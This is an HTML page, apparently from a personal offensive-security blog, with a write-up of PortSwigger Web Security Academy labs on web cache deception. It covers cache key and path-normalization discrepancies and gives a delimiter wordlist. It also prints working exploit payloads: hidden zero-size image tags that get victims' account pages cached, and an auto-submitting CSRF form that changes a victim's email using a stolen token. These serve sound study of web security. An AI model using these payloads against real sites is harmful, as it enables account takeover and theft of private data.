@@ -1,0 +1,676 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>root💀senseicat:~#</title>
+  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
+  <meta name="theme-color" content="#e8f2fb">
+  <script>
+    (function () {
+      try {
+        var pref = localStorage.getItem("sensei-theme-v2");
+        if (pref === "dark") document.documentElement.classList.add("dark");
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body class="window-open win-max">
+
+  <!-- Shared icon sprite -->
+  <svg class="sprite" aria-hidden="true" focusable="false">
+    <defs>
+      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
+      </linearGradient>
+      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
+      </linearGradient>
+      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
+      </linearGradient>
+      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
+      </linearGradient>
+      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
+      </linearGradient>
+      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
+      </linearGradient>
+    </defs>
+
+    <symbol id="i-win" viewBox="0 0 24 24">
+      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
+      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
+      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
+      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
+    </symbol>
+
+    <symbol id="i-folder" viewBox="0 0 48 48">
+      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
+      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
+      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
+    </symbol>
+
+    <symbol id="i-doc" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
+      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
+    </symbol>
+
+    <symbol id="i-pdf" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
+      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
+      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
+    </symbol>
+
+    <symbol id="i-bin" viewBox="0 0 48 48">
+      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
+      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
+      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
+      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
+      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
+    </symbol>
+
+    <symbol id="i-star" viewBox="0 0 24 24">
+      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
+    </symbol>
+
+    <symbol id="i-globe" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
+      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
+    </symbol>
+
+    <symbol id="i-shield" viewBox="0 0 24 24">
+      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
+      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+    <symbol id="i-term" viewBox="0 0 24 24">
+      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
+      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-github" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
+    </symbol>
+
+    <symbol id="i-x" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
+    </symbol>
+
+    <symbol id="i-net" viewBox="0 0 24 24">
+      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
+      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
+      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
+      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
+    </symbol>
+
+    <symbol id="i-vol" viewBox="0 0 24 24">
+      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
+      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-power" viewBox="0 0 24 24">
+      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-info" viewBox="0 0 48 48">
+      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
+      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
+      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
+    </symbol>
+
+    <symbol id="i-chev" viewBox="0 0 16 16">
+      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+
+    <symbol id="i-cat" viewBox="0 0 48 48">
+      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
+      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
+      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
+      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-headband" viewBox="0 0 48 48">
+      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
+      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
+      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
+      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
+      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
+      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
+      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
+    </symbol>
+
+    <symbol id="i-shuriken" viewBox="0 0 24 24">
+      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
+      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
+    </symbol>
+
+    <symbol id="i-moon" viewBox="0 0 24 24">
+      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
+    </symbol>
+
+    <symbol id="i-sun" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
+      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
+        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+      </g>
+    </symbol>
+  </svg>
+
+  <div class="wallpaper" aria-hidden="true">
+    <span class="sun"></span>
+    <span class="glow g1"></span>
+    <span class="glow g2"></span>
+    <span class="glow g3"></span>
+    <span class="hill"></span>
+  </div>
+
+  <div class="desktop">
+    <div class="desktop-icons" aria-label="Desktop shortcuts">
+      <a class="dicon" href="/">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
+        <span>My Blog</span>
+      </a>
+      <a class="dicon" href="/#notes">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
+        <span>Notes</span>
+      </a>
+      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
+        <span>Resume.pdf</span>
+      </a>
+      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
+        <span>Recycle Bin</span>
+      </button>
+    </div>
+
+    <div class="workspace">
+      <main class="window" id="win" data-state="open">
+        <header class="titlebar" id="titlebar" title="Double-click to maximize">
+          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+          <span class="tb-title">File Explorer</span>
+          <span class="tb-sub">&mdash; Cache_Deception</span>
+          <div class="window-controls">
+            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
+            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
+            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
+          </div>
+        </header>
+
+        <div class="window-frame">
+
+          <div class="explorer">
+            <aside class="sidebar" aria-label="Blog navigation">
+              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
+              <a class="side-link" href="/">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
+              </a>
+              <a class="side-link" href="/#notes">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
+              </a>
+              <a class="side-link" href="/#articles">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
+              </a>
+              <a class="side-link" href="/#tryhackme">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
+              </a>
+              <a class="side-link" href="/#hack-the-box">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
+              </a>
+              <a class="side-link" href="/#proving-grounds">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
+              </a>
+              <a class="side-link" href="/#vulnhub">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
+              </a>
+
+            </aside>
+
+            <section class="content" id="content">
+              
+              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
+              
+              
+              
+              
+              <hr>
+<h3 id="web-cache-deception">Web Cache Deception</h3>
+<hr>
+<ul>
+<li>
+<p>Web cache deception is a vulnerability that enables an attacker to trick a web cache into storing sensitive, dynamic content. It's caused by discrepancies between how the cache server and origin server handle requests.In a web cache deception attack, an attacker persuades a victim to visit a malicious URL, inducing the victim's browser to make an ambiguous request for sensitive content. The cache misinterprets this as a request for a static resource and stores the response. The attacker can then request the same URL to access the cached response, gaining unauthorized access to private information.</p>
+</li>
+<li>
+<p>Constructing a Web Cache Deception Attack-:</p>
+</li>
+<li>
+<p>Focus on http verbs like <code>GET</code>,<code>HEAD</code> OR <code>OPTIONS</code> as objects that alter state are not always cached.</p>
+</li>
+<li>
+<p>Discrepancies in how the path is processed by the cache and origin server e.g</p>
+</li>
+<li>
+<p>Map URLs to resources.</p>
+</li>
+<li>
+<p>Process delimiter characters.</p>
+</li>
+<li>
+<p>Normalize paths.</p>
+</li>
+<li>
+<p>Craft a malicious URL that uses the discrepancy to trick the cache into storing a dynamic response. When the victim accesses the URL, their response is stored in the cache. Using Burp, you can then send a request to the same URL to fetch the cached response containing the victim's data.</p>
+</li>
+<li>
+<p>Always add a cache buster-&gt;</p>
+</li>
+</ul>
+<blockquote>
+<p>As both URL path and any query parameters are typically included in the cache key, you can change the key by adding a query string to the path and changing it each time you send a request. Automate this process using the Param Miner extension. To do this, once you've installed the extension, click on the top-level Param miner &gt; Settings menu, then select Add dynamic cachebuster. Burp now adds a unique query string to every request that you make. You can view the added query strings in the Logger tab.</p>
+</blockquote>
+<ul>
+<li>
+<p>Detecting Cache responses-:</p>
+</li>
+<li>
+<p>The X-Cache header provides information about whether a response was served from the cache. Typical values include:</p>
+</li>
+<li>
+<p>X-Cache: hit - The response was served from the cache.</p>
+</li>
+<li>
+<p>X-Cache: miss - The cache did not contain a response for the request's key, so it was fetched from the origin server. In most cases, the response is then cached. To confirm this, send the request again to see whether the value updates to hit.</p>
+</li>
+<li>
+<p>X-Cache: dynamic - The origin server dynamically generated the content. Generally this means the response is not suitable for caching.</p>
+</li>
+<li>
+<p>X-Cache: refresh - The cached content was outdated and needed to be refreshed or revalidated.</p>
+</li>
+<li>
+<p>Exploiting Static extension cache rule-:</p>
+</li>
+<li>
+<p>Cache rules often target static resources by matching common file extensions like .css or .js. This is the default behavior in most CDNs.</p>
+</li>
+<li>
+<p>URL path mapping is the process of associating URL paths with resources on a server, such as files, scripts, or command executions. There are a range of different mapping styles used by different frameworks and technologies. Two common styles are traditional URL mapping and RESTful URL mapping.</p>
+</li>
+</ul>
+<hr>
+<h3 id="challenge-exploiting-path-mapping-for-web-cache-deception">Challenge-: Exploiting path mapping for web cache deception</h3>
+<hr>
+<ul>
+<li>Traditional mapping is in use and we notice that <code>.css</code> gets cached since we receive the <code>X-Cache: miss</code> header in our response.</li>
+</ul>
+  <img width="628" height="135" alt="image" src="https://github.com/user-attachments/assets/58f0c4cc-7c2d-45ca-95bb-05c516ba71cf" />
+<ul>
+<li>Normalizing it by ending with <code>my-account/index.css?x=y</code> and using a cache buster which returns the page and exposes the url discrepancy-:</li>
+</ul>
+<img width="731" height="162" alt="image" src="https://github.com/user-attachments/assets/d339ca26-5c26-44e1-9243-8d58f584d8e2" />
+<ul>
+<li>Exploiting carlos with csrf html payload,don't forget our cache buster-:</li>
+</ul>
+<pre><code class="language-html">&lt;! doctype html&gt;
+&lt;html&gt;
+&lt;img src=&quot;https://0ab1008c04140d638237339a00f200c8.web-security-academy.net/my-account/index.css?cache=busted&quot; width=&quot;0&quot; height=&quot;0&quot; /&gt;
+&lt;/html&gt;
+</code></pre>
+<ul>
+<li>Hit -:</li>
+</ul>
+<img width="778" height="112" alt="image" src="https://github.com/user-attachments/assets/85e6b412-a48e-4500-8bdd-f2822b0217ed" />
+<hr>
+<h3 id="delimeter-discrepancies">Delimeter Discrepancies</h3>
+<hr>
+<ul>
+<li>Discrepancies in how the cache and origin server use characters and strings as delimiters can result in web cache deception vulnerabilities. Consider the example <code>/profile;foo.css</code></li>
+<li>E.g
+<ul>
+<li>The Java Spring framework uses the ; character to add parameters known as matrix variables. An origin server that uses Java Spring would therefore interpret ; as a delimiter. It truncates the path after /profile and returns profile information.</li>
+<li>The Ruby on Rails framework uses <code>.</code> as a delimiter to specify the response format:</li>
+<li>This request uses the .ico extension, which isn't recognized by Ruby on Rails. The default HTML formatter handles the request and returns the user profile information. In this situation, if the cache is configured to store responses for requests ending in .ico, it would cache and serve the profile information as if it were a static file.</li>
+<li>The OpenLiteSpeed server uses the encoded null %00 character as a delimiter. An origin server that uses OpenLiteSpeed would therefore interpret the path as /profile.</li>
+</ul>
+</li>
+<li>Exploiting Delimeter Discrepancies-:</li>
+</ul>
+<blockquote>
+<p>Some delimiter characters may be processed by the victim's browser before it forwards the request to the cache. This means that some delimiters can't be used in an exploit. For example, browsers URL-encode characters like {, }, &lt;, and &gt;, and use # to truncate the path.If the cache or origin server decodes these characters, it may be possible to use an encoded version in an exploit.</p>
+</blockquote>
+<hr>
+<h3 id="chall-2-exploiting-path-delimiters-for-web-cache-deception">Chall 2-: Exploiting path delimiters for web cache deception</h3>
+<hr>
+<ul>
+<li>Delimiter discrepancies-:</li>
+</ul>
+<pre><code>/my-account;index.ico?x=y
+</code></pre>
+<ul>
+<li>Exploit-:</li>
+</ul>
+<pre><code class="language-html">&lt;! doctype html&gt;
+&lt;html&gt;
+&lt;img src=&quot;https://0ab0003103cea50c82e1b5cb006700ed.web-security-academy.net/my-account;index.ico?fooz=bar&quot; width=&quot;0&quot; height=&quot;0&quot; /&gt;
+&lt;/html&gt;
+</code></pre>
+<ul>
+<li>Hit-:</li>
+</ul>
+<img width="775" height="265" alt="image" src="https://github.com/user-attachments/assets/6d4aca2c-5fc1-4747-828a-91104f632a04" />
+<hr>
+<h3 id="delimeter-decoding-discrepancies">Delimeter Decoding Discrepancies</h3>
+<hr>
+<ul>
+<li>
+<p>Let's take this into consideration e.g <code>/profile%23wcd.css</code> which decodes to <code>#</code></p>
+</li>
+<li>
+<p>Cache sees it plainly as <code>/profile%23wcd.css</code> and caches it but the origin server decodes it and sees it as a discrepamcy</p>
+</li>
+<li>
+<p>Some cache servers may decode the URL and then forward the request with the decoded characters. Others first apply cache rules based on the encoded URL, then decode the URL and forward it to the next server. These behaviors can also result in discrepancies in the way cache and origin server interpret the URL path. Consider the example <code>/myaccount%3fwcd.css</code>:</p>
+</li>
+<li>
+<p>It checks the urlencoded one , apply cache rules and sends it to the origin server</p>
+</li>
+<li>
+<p>Which sees it as a normal url and returns the profile</p>
+</li>
+</ul>
+<hr>
+<h3 id="exploiting-static-directory-cache-rules">Exploiting static directory cache rules</h3>
+<hr>
+<ul>
+<li>It's common practice for web servers to store static resources in specific directories. Cache rules often target these directories by matching specific URL path prefixes, like /static, /assets, /scripts, or /images. These rules can also be vulnerable to web cache deception.</li>
+<li>Discrepancies in how the cache and origin server normalize the URL can enable an attacker to construct a path traversal payload that is interpreted differently by each parser. Consider the example <code>/static/..%2fprofile</code>:</li>
+<li>Cache server might not decode it , apply cache rules and also return it to the Origin server leading to cache deception</li>
+</ul>
+<hr>
+<h3 id="challenge-exploiting-origin-server-normalization-for-web-cache-deception">Challenge:  Exploiting origin server normalization for web cache deception</h3>
+<hr>
+<ul>
+<li>Caching is a based on static assets storage <code>/resources/</code>-:</li>
+</ul>
+<pre><code>/resources/..%2fmy-account
+</code></pre>
+<ul>
+<li>Exploit-:</li>
+</ul>
+<pre><code class="language-html">&lt;! doctype html&gt;
+&lt;html&gt;
+&lt;img src=&quot;https://0a3d005204fb5c738344fc6f003b00b2.web-security-academy.net/resources/..%2fmy-account?foo=bar&quot; width=&quot;0&quot; height=&quot;0&quot; /&gt;
+&lt;/html&gt;
+</code></pre>
+<ul>
+<li>Hit-:</li>
+</ul>
+<img width="767" height="181" alt="image" src="https://github.com/user-attachments/assets/0e436064-0a59-4f06-b912-6f7fc636ac2c" />
+<hr>
+<h3 id="exploiting-normalization-by-the-cache-server">Exploiting normalization by the cache server</h3>
+<hr>
+<ul>
+<li>If the cache server resolves encoded dot-segments but the origin server doesn't, you can attempt to exploit the discrepancy by constructing a payload according to the following structure:</li>
+</ul>
+<pre><code>/&lt;dynamic-path&gt;%2f%2e%2e%2f&lt;static-directory-prefix&gt;
+</code></pre>
+<ul>
+<li>
+<p>In this situation, path traversal alone isn't sufficient for an exploit. For example, consider how the cache and origin server interpret the payload <code>/profile%2f%2e%2e%2fstatic</code>:</p>
+</li>
+<li>
+<p>The cache interprets the path as: <code>/static</code> because it url decodes it</p>
+</li>
+<li>
+<p>The origin server interprets the path as: <code>/profile%2f%2e%2e%2fstatic</code></p>
+</li>
+<li>
+<p>Always find a delimiter e.g</p>
+</li>
+<li>
+<p>For example, consider the payload <code>/profile;%2f%2e%2e%2fstatic</code>. The origin server uses <code>;</code> as a delimiter:</p>
+</li>
+<li>
+<p>The cache interprets the path as: /static</p>
+</li>
+<li>
+<p>The origin server interprets the path as: /profile</p>
+</li>
+</ul>
+<hr>
+<h3 id="challenge-exploiting-cache-server-normalization-for-web-cache-deception">Challenge-:  Exploiting cache server normalization for web cache deception</h3>
+<hr>
+<ul>
+<li>The cache server decodes and normalizes the url, leaving <code>/resources</code> only but the delimeter pops up because the origin-server decodes <code>#</code>-:</li>
+</ul>
+<pre><code>/my-account%23%2f%2e%2e%2fresources?x=y
+</code></pre>
+<ul>
+<li>Exploit-:</li>
+</ul>
+<pre><code class="language-html">&lt;! doctype html&gt;
+&lt;html&gt;
+&lt;img src=&quot;https://0a0b00bb037199bf8098120f00cc00fa.web-security-academy.net/my-account%23%2f%2e%2e%2fresources?foo=y&quot; width=&quot;0&quot; height=&quot;0&quot; /&gt;
+&lt;/html&gt;
+</code></pre>
+<ul>
+<li>Hit-:</li>
+</ul>
+<img width="772" height="289" alt="image" src="https://github.com/user-attachments/assets/efa1b2a6-4329-4e19-8830-ba461a497a78" />
+<hr>
+<h3 id="exploiting-file-name-cache-rules">Exploiting file name cache rules</h3>
+<hr>
+<ul>
+<li>Certain files such as robots.txt, index.html, and favicon.ico are common files found on web servers. They're often cached due to their infrequent changes. Cache rules target these files by matching the exact file name string.</li>
+<li>To identify whether there is a file name cache rule, send a GET request for a possible file and see if the response is cached.</li>
+<li>To test how the cache normalizes the URL path, send a request with a path traversal sequence and an arbitrary directory before the file name. For example, /profile%2f%2e%2e%2findex.html:</li>
+<li>If the response is cached, this indicates that the cache normalizes the path to <code>/index.html</code>.</li>
+<li>If the response isn't cached, this indicates that the cache doesn't decode the slash and resolve the dot-segment, interpreting the path as <code>/profile%2f%2e%2e%2findex.html</code>.</li>
+</ul>
+<hr>
+<h3 id="challenge-exploiting-exact-match-cache-rules-for-web-cache-deception">Challenge-: Exploiting exact-match cache rules for web cache deception</h3>
+<hr>
+<ul>
+<li>Delimeter's wordlist-&gt;</li>
+</ul>
+<pre><code class="language-text">!
+&quot;
+#
+$
+%
+&amp;
+'
+(
+)
+*
++
+,
+-
+.
+/
+:
+;
+&lt;
+=
+&gt;
+?
+@
+[
+\
+]
+^
+_
+`
+{
+|
+}
+~
+%21
+%22
+%23
+%24
+%25
+%26
+%27
+%28
+%29
+%2A
+%2B
+%2C
+%2D
+%2E
+%2F
+%3A
+%3B
+%3C
+%3D
+%3E
+%3F
+%40
+%5B
+%5C
+%5D
+%5E
+%5F
+%60
+%7B
+%7C
+%7D
+%7E
+</code></pre>
+<ul>
+<li>Normalization requires the <code>cache file</code> key and also the static resources directory plus a delimeter.See-:</li>
+</ul>
+<pre><code class="language-url">/my-account;%2f%2e%2e%2fresources%2f%2e%2e%2frobots.txt
+</code></pre>
+<ul>
+<li>Exploit-:</li>
+</ul>
+<pre><code class="language-html">&lt;! doctype html&gt;
+&lt;html&gt;
+&lt;img src=&quot;https://0acc00430356efd28006038d00d9002c.web-security-academy.net/my-account;%2f%2e%2e%2fresources%2f%2e%2e%2frobots.txt?cache=buster&quot; width=&quot;0&quot; height=&quot;0&quot; /&gt;
+&lt;/html&gt;
+</code></pre>
+<ul>
+<li>CSRF-token stolen, post based CSRF-:</li>
+</ul>
+<pre><code class="language-html">&lt;html&gt;
+  &lt;body&gt;
+    &lt;form action=&quot;https://0acc00430356efd28006038d00d9002c.web-security-academy.net/my-account/change-email&quot; method=&quot;POST&quot;&gt;
+      &lt;input type=&quot;hidden&quot; name=&quot;email&quot; value=&quot;attacker-controlled@email.com&quot;&gt;
+      &lt;input type=&quot;hidden&quot; name=&quot;csrf&quot; value=&quot;JxVei2N6sWi4VwvX1p7dVyqbxA2TDFPj&quot;&gt;
+    &lt;/form&gt;
+    
+    &lt;script&gt;
+      // Automatically submits the form as soon as the page loads
+      document.forms[0].submit();
+    &lt;/script&gt;
+  &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+
+              
+              <footer class="site-foot">
+                <span>&copy; 2027 SENSEIXENUS</span>
+                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
+              </footer>
+            </section>
+          </div>
+
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
+
+  <nav class="taskbar" aria-label="Taskbar">
+    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
+      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+    </button>
+    <span class="tb-sep" aria-hidden="true"></span>
+    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
+      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
+      <span class="task-label">File Explorer</span>
+    </button>
+
+    <div class="tray">
+      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
